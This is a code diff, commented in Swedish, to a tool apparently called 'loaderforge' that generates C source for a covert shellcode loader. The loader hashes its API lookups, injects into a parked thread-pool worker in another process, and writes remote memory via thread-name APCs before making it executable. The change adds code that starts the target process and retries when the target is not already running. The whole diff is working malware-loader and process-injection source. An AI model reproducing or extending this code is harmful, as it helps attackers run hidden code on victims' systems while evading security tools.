@@ -60,6 +60,7 @@ API_NAMES = (
     "CreateToolhelp32Snapshot", "Process32FirstW", "Process32NextW",
     "GetProcessHeap", "VirtualAllocEx", "VirtualProtectEx", "VirtualFreeEx",
     "GetThreadDescription",
+    "CreateProcessW", "Sleep",
 )
 
 
@@ -236,6 +237,11 @@ TEMPLATES["main.c"] = r"""// loaderforge-genererad loader — main.c
 #include "inject.h"
 #include "mem.h"
 
+// Fallback när target inte kör: spawn + retries (en färsk process parkar sin
+// TPP-worker inom ms; retries ger den tid att hinna parka alertabelt)
+#define LT_SPAWN_RETRIES                    10
+#define LT_SPAWN_WAIT_MS                    200
+
 int wmain(VOID)
 {
     TP_INJECT_TARGET Target  = { 0 };
@@ -244,6 +250,8 @@ int wmain(VOID)
     PVOID            pBase   = NULL;
     HANDLE           hHeap   = NULL;
     SIZE_T           cbWrapped = 0;
+    BOOL             bTarget = FALSE;
+    ULONG            uRetry  = 0;
     int              iExit   = -1;
 
     if (!ResolveApi())
@@ -252,7 +260,23 @@ int wmain(VOID)
     if (!ProbeTppVFuncs())
         goto _END;
 
-    if (!FindTpInjectTarget("{{TARGET_PROCESS}}", &Target))
+    bTarget = FindTpInjectTarget("{{TARGET_PROCESS}}", &Target);
+
+    // Fallback: target kör inte — starta den och försök igen tills dess
+    // TPP-worker parkat sig (FindTpInjectTarget kräver en parkad worker)
+    if (!bTarget)
+    {
+        if (!SpawnTargetProcess("{{TARGET_PROCESS}}"))
+            goto _END;
+
+        for (uRetry = 0; uRetry < LT_SPAWN_RETRIES && !bTarget; uRetry++)
+        {
+            g_Api.pSleep(LT_SPAWN_WAIT_MS);
+            bTarget = FindTpInjectTarget("{{TARGET_PROCESS}}", &Target);
+        }
+    }
+
+    if (!bTarget)
         goto _END;
 
     hHeap = g_Api.pGetProcessHeap();
@@ -550,6 +574,9 @@ BOOL ResolveApi(VOID)
     RESOLVE(hK32,   pCreateToolhelp32Snapshot,        API_HASH_CREATETOOLHELP32SNAPSHOT);
     RESOLVE(hK32,   pProcess32FirstW,                 API_HASH_PROCESS32FIRSTW);
     RESOLVE(hK32,   pProcess32NextW,                  API_HASH_PROCESS32NEXTW);
+    // kernel32: spawn av target + retry-paus (fallback när target inte kör)
+    RESOLVE(hK32,   pCreateProcessW,                  API_HASH_CREATEPROCESSW);
+    RESOLVE(hK32,   pSleep,                           API_HASH_SLEEP);
     // kernel32: heap-handle till RtlAllocateHeap/RtlFreeHeap (ntdll)
     RESOLVE(hK32,   pGetProcessHeap,                  API_HASH_GETPROCESSHEAP);
     // kernel32: fjärrminne (RW -> RX)
@@ -872,6 +899,8 @@ typedef NTSTATUS (NTAPI *fn_TpReleaseJobNotification)(PVOID);
 typedef HANDLE (WINAPI *fn_CreateToolhelp32Snapshot)(DWORD, DWORD);
 typedef BOOL (WINAPI *fn_Process32FirstW)(HANDLE, LPPROCESSENTRY32W);
 typedef BOOL (WINAPI *fn_Process32NextW)(HANDLE, LPPROCESSENTRY32W);
+typedef BOOL (WINAPI *fn_CreateProcessW)(LPCWSTR, LPWSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID, LPCWSTR, LPSTARTUPINFOW, LPPROCESS_INFORMATION);
+typedef VOID (WINAPI *fn_Sleep)(DWORD);
 typedef HRESULT (WINAPI *fn_GetThreadDescription)(HANDLE, PWSTR*);
 typedef HANDLE (WINAPI *fn_GetProcessHeap)(VOID);
 typedef PVOID (NTAPI *fn_RtlAllocateHeap)(PVOID, ULONG, SIZE_T);
@@ -926,6 +955,9 @@ typedef struct _API_IMPORTS {
     fn_CreateToolhelp32Snapshot         pCreateToolhelp32Snapshot;
     fn_Process32FirstW                  pProcess32FirstW;
     fn_Process32NextW                   pProcess32NextW;
+    // kernel32: spawn av target + retry-paus (fallback när target inte kör)
+    fn_CreateProcessW                   pCreateProcessW;
+    fn_Sleep                            pSleep;
     // kernel32: heap-handle till RtlAllocateHeap/RtlFreeHeap (ntdll)
     fn_GetProcessHeap                   pGetProcessHeap;
     // kernelbase: TNC APC-rutin (kernel32:en ar en api-set-forwarder)
@@ -1525,6 +1557,34 @@ static BOOL FindProcessIdByNameA(IN PCSTR pszProcessName, OUT PDWORD pdwPid)
     return bFound;
 }
 
+// ---------------------------------------------------------------------------
+// Fallback: startar target-processen om den inte redan kör — TNC-leveransen
+// kräver en levande process med en parkad TPP-worker att drainera APC:erna.
+// ASCII-namnet breddas till wide samma väg som i FindProcessIdByNameA.
+// lpCommandLine (inte lpApplicationName) gör att sökordningen sätter
+// systemkatalogerna först — blott namn resolvas till System32-exemplaren.
+// ---------------------------------------------------------------------------
+BOOL SpawnTargetProcess(IN PCSTR pszProcessName)
+{
+    WCHAR               wszCmd[260]  = { 0 };
+    STARTUPINFOW        Si           = { 0 };
+    PROCESS_INFORMATION Pi           = { 0 };
+    SIZE_T              i;
+
+    for (i = 0; pszProcessName[i] && i < 258; i++)
+        wszCmd[i] = (WCHAR)((BYTE)pszProcessName[i]);
+
+    Si.cb = sizeof(Si);
+
+    if (!g_Api.pCreateProcessW(NULL, wszCmd, NULL, NULL, FALSE, 0, NULL, NULL, &Si, &Pi))
+        return FALSE;
+
+    // Handle behövs ej — FindTpInjectTarget reopenar target via NtOpenProcess
+    g_Api.pNtClose(Pi.hProcess);
+    g_Api.pNtClose(Pi.hThread);
+    return TRUE;
+}
+
 // Valjer en parkad TPP-worker-trad: tradden maste vanta i karns-kon med
 // ThreadState == Waiting && WaitReason == WrQueue (alertable — annars
 // draineras aldrig TNC:s APC-kedjor) och vara en riktig TppWorkerThread
@@ -2049,6 +2109,7 @@ typedef struct _TP_INJECT_TARGET {
 #define RESTORE_STUB_IMM64_OFFSET           0x16    // imm64: &TP_DIRECT.Callback
 
 BOOL FindTpInjectTarget(IN PCSTR pszProcessName, OUT PTP_INJECT_TARGET pTarget);
+BOOL SpawnTargetProcess(IN PCSTR pszProcessName);
 BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread,
                                  IN PVOID pDst, IN const BYTE* pbData, IN ULONG cbLen);
 VOID EmitRestoreStub(OUT PBYTE pStub, IN PVOID pOriginalCallback, IN PVOID pTpDirectCallbackVA);
